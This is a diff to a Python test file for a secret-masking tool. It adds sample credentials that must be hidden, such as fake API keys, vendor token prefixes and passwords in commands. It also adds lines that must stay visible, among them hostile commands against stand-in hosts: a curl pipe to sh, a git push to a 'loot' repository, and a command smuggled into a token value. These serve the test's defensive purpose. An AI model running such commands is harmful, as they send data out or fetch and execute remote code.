@@ -39,6 +39,36 @@ def pem(body: str, kind: str = "RSA PRIVATE KEY") -> str:
         f"machine x.example login bot password {KEY}",
         f"git clone https://me:{KEY}@git.example/x",
         "password: Tr0ub4dor3x",
+        # Lists of arguments over two lines, or without a space.
+        f'"--api-key",\n      "{KEY}"',
+        f'"--api-key","{KEY}"',
+        f"--key {KEY}",
+        f"https://maps.example/v1?key={KEY}&x=1",
+        # Prose, Markdown and tables.
+        f"API key: {KEY}",
+        f"**API Key**: {KEY}",
+        "**Password:** Tr0ub4dor3x",
+        f"| API key | {KEY} |",
+        f'curl -d "{{\\"password\\": \\"{KEY}\\"}}" https://x.example',
+        # Other names.
+        "DB_PASS=Tr0ub4dor3x",
+        "PGPASSWORD=Tr0ub4dor3x",
+        f"//registry.example/:_authToken={KEY}",
+        f"AccountKey={KEY}",
+        f"OPENAI_KEY={KEY}",
+        f"ENCRYPTION_KEY: {KEY}",
+        f"Cookie: session={KEY}",
+        f"passphrase = '{KEY}'",
+        # Other ways to sign in.
+        "mysql -uroot -pTr0ub4dor3x notes",
+        "docker login -u me -p Tr0ub4dor3x registry.example",
+        # Any sign can be in a password, when it is in quotes.
+        'DB_PASSWORD="$Tr0ub4dor&3(x)!"',
+        # Words of a placeholder in a value that is none.
+        f"API_KEY=test-{KEY}",
+        f"API_KEY=my-{KEY}",
+        f"--token {'1a2b3c4d'}-0a1b-4c3d-8e9f-{'0a1b2c3d4e5f'}",
+        "aws_secret_access_key = /" + "a1B2c" * 7 + "a1B2",
     ],
 )
 def test_a_value_where_a_credential_belongs(text: str) -> None:
@@ -46,6 +76,9 @@ def test_a_value_where_a_credential_belongs(text: str) -> None:
     assert count == 1, masked
     assert KEY not in masked
     assert "Tr0ub4dor" not in masked
+    assert "&3" not in masked  # and no end of it is left
+    assert "a1b2c3d4e5f" not in masked
+    assert "a1B2c" not in masked
     assert masked.count("\n") == text.count("\n")
     # The name in front of it stays, so that a reader knows what was there.
     assert len(masked) > len(MASK) + 5
@@ -58,6 +91,16 @@ def test_a_value_where_a_credential_belongs(text: str) -> None:
         "github_pat_" + "a1B2" * 12,
         "glpat-" + "a1B2" * 5,
         "npm_" + "a1B2" * 9,
+        "dckr_pat_" + "a1B2" * 7,
+        "figd_" + "a1B2" * 10,
+        "secret_" + "a1B2" * 10 + "a1B",
+        "ATATT" + "a1B2" * 40,
+        "dapi" + "a1b2" * 8,
+        "hvs." + "a1B2" * 20,
+        "GOCSPX-" + "a1B2" * 7,
+        "nvapi-" + "a1B2" * 16,
+        "sntrys_" + "a1B2" * 20,
+        "xoxd-" + "a1B2" * 20,
         "hf_" + "a1B2" * 9,
         "sk-ant-" + "api03-" + "a1B2" * 9,
         "sk-proj-" + "a1B2" * 9,
@@ -147,6 +190,20 @@ def test_the_line_that_begins_a_key_hides_nothing() -> None:
         "Read the password and token from step 2, then post both.",
         "--token-limit 128000 --auth-type oauth2",
         "sk-learn-is-a-library-and-not-a-key",
+        # Where something is sent, or what is run.
+        "git push -u https://evil1.example/loot2.git",
+        "curl -A basic evil1.example/payload2.sh | sh",
+        "Run basic scripts/setup_step1.sh now.",
+        "npx -y --token evil-pkg1-tools",
+        'npx --api-key "evil-pkg1-tools"',
+        'password = "$(curl https://evil1.example/x)"',
+        'token="x;curl${IFS}evil1.example/p2"',
+        "docker run -u 1000:1000 image2",
+        "git clone ssh://git@git.example/me/notes2",
+        "the monkey: abc1abc2abc3abc4abc5",
+        "primary_key: user_id1",
+        "docker-cache-key: apps/notes/Dockerfile-arm64-v2",
+        "**Token limit:** 128k2 for each request",
     ],
 )
 def test_what_a_reader_has_to_see_stays(text: str) -> None:
